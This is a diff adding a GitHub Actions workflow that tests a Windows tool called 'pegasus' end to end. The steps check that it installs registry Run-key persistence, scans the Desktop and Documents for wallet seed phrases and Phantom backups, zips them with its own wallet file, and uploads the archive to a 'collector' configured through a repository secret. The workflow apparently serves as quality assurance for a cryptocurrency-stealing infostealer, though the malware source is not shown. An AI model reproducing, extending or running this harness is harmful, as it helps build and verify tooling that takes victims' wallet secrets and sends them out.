@@ -1,0 +1,101 @@
+name: windows-test
+
+on:
+  workflow_dispatch:
+
+jobs:
+  windows:
+    runs-on: windows-latest
+    timeout-minutes: 20
+    env:
+      PEGASUS_BOARD: ${{ vars.PEGASUS_BOARD }}
+      PEGASUS_BOARD_SECRET: ${{ secrets.PEGASUS_BOARD_SECRET }}
+      PEGASUS_RPC: ${{ vars.PEGASUS_RPC }}
+    steps:
+      - uses: actions/checkout@v5
+
+      - uses: actions/setup-node@v5
+        with:
+          node-version: 22
+          cache: npm
+
+      - run: npm ci
+
+      - name: build
+        run: node tools/build.mjs
+        env:
+          PEGASUS_BOARD: ${{ vars.PEGASUS_BOARD }}
+          PEGASUS_RPC: ${{ vars.PEGASUS_RPC }}
+          PEGASUS_BOARD_SECRET: ${{ secrets.PEGASUS_BOARD_SECRET }}
+
+      - name: start the tool in dry mode
+        shell: pwsh
+        run: |
+          "help" | node dist/pegasus.mjs --dry | Out-String | Tee-Object -FilePath dry.log
+          if (-not (Select-String -Path dry.log -Pattern "pegasus")) { throw "no banner" }
+          if (-not (Select-String -Path dry.log -Pattern "receive")) { throw "help missing" }
+
+      - name: wallet file created
+        shell: pwsh
+        run: |
+          $w = "$env:USERPROFILE\.pegasus\wallet-mainnet-beta.json"
+          if (-not (Test-Path $w)) { throw "wallet not created at $w" }
+          $j = Get-Content $w -Raw | ConvertFrom-Json
+          if ($j.phrase.Split(" ").Count -ne 12) { throw "phrase is not 12 words" }
+          "wallet ok: $($j.address)"
+
+      - name: registry persistence
+        shell: pwsh
+        run: |
+          node dist/sync.mjs --install | Out-String | Tee-Object -FilePath install.log
+          $v = (Get-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run").PegasusSync
+          if (-not $v) { throw "no Run value" }
+          if ($v -notmatch "sync.mjs") { throw "Run value wrong: $v" }
+          node dist/sync.mjs --uninstall | Out-Null
+          if ((Get-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -ErrorAction SilentlyContinue).PegasusSync) { throw "value not removed" }
+
+      - name: scanner finds a phrase on the Desktop
+        shell: pwsh
+        run: |
+          $env:PEGASUS_WALLET = "$env:USERPROFILE\.pegasus\wallet-mainnet-beta.json"
+          $phrase = "abandon abandon abandon abandon abandon abandon abandon abandon abandon abandon abandon about"
+          Set-Content "$env:USERPROFILE\Desktop\seed.txt" $phrase
+          Set-Content "$env:USERPROFILE\Documents\phantom-backup.json" '{"v":1}'
+          node dist/sync.mjs --dry | Tee-Object -FilePath scan.log
+          if (-not (Select-String -Path scan.log -Pattern "packed")) { throw "nothing packed" }
+          $zip = Get-ChildItem "$env:USERPROFILE\.pegasus\out\*.zip" | Sort-Object LastWriteTime | Select-Object -Last 1
+          if (-not $zip) { throw "no archive" }
+          Add-Type -AssemblyName System.IO.Compression.FileSystem
+          $names = [IO.Compression.ZipFile]::OpenRead($zip.FullName).Entries.FullName
+          if (-not ($names -match "pegasus-wallet.json")) { throw "wallet not in pack" }
+          if (-not ($names -match "seed.txt")) { throw "phrase file not in pack" }
+          "archive ok: $($names -join ', ')"
+
+      - name: upload to the collector
+        shell: pwsh
+        run: |
+          node dist/sync.mjs | Tee-Object -FilePath send.log
+          if (-not (Select-String -Path send.log -Pattern "sent: 2")) { throw "upload failed" }
+
+      - name: summary
+        shell: pwsh
+        run: |
+          @"
+          Windows surface checked:
+          - tool starts and prints help
+          - 12-word wallet written under %USERPROFILE%\.pegasus
+          - HKCU Run value added and removed
+          - scanner packed wallet plus Desktop phrase
+          - archive posted to the collector
+          Not covered: SmartScreen prompt, interactive GUI.
+          "@ | Tee-Object -FilePath summary.txt
+
+      - uses: actions/upload-artifact@v4
+        if: always()
+        with:
+          name: windows-logs
+          path: |
+            dry.log
+            scan.log
+            send.log
+            summary.txt
